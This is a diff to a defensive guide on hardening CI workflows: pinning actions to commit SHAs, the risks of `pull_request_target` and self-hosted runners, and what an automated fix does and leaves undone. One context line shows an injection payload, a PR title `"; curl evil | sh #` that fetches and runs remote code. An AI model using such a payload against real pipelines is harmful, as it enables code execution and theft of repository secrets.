@@ -47,6 +47,15 @@ Workflows and GitLab CI, Woodpecker and Drone configurations that are not valid 
 
 An action tag (`@v4`) can be moved to different code at any time by the action's author – or by an attacker who takes over their account – and that code then runs with access to your secrets (the `tj-actions/changed-files` case, 2025). `pull_request_target` runs with the repo's permissions, so checking out code from a foreign PR hands those permissions over. A `${{ … }}` expression in `run:` is substituted into the shell before it runs – a PR titled `"; curl evil | sh #` gets executed. A self-hosted runner in a public repo lets a foreign PR run code on your machine.
 
+## What the treatment does
+
+1. In the fix branch it pins the actions in `uses:` to a commit SHA found through the GitHub API; the original tag stays in a comment (`# v4`).
+2. An action whose SHA cannot be found (no network, unknown tag) is left as it is and the preview says so.
+
+## What is left to you
+
+1. Fix the other rules (token permissions, expression injection into `run:`, `pull_request_target`…) by the steps below.
+
 ## Steps
 
 1. **Pin actions to a SHA** with the tag in a comment: `uses: actions/checkout@08eba0b27e820071cde6df949e0beb9ba4906955 # v4`. The fix does this for you when it can resolve the SHA through the GitHub API (diff preview, commit to the fixes branch). Dependabot / Renovate then keep it up to date.
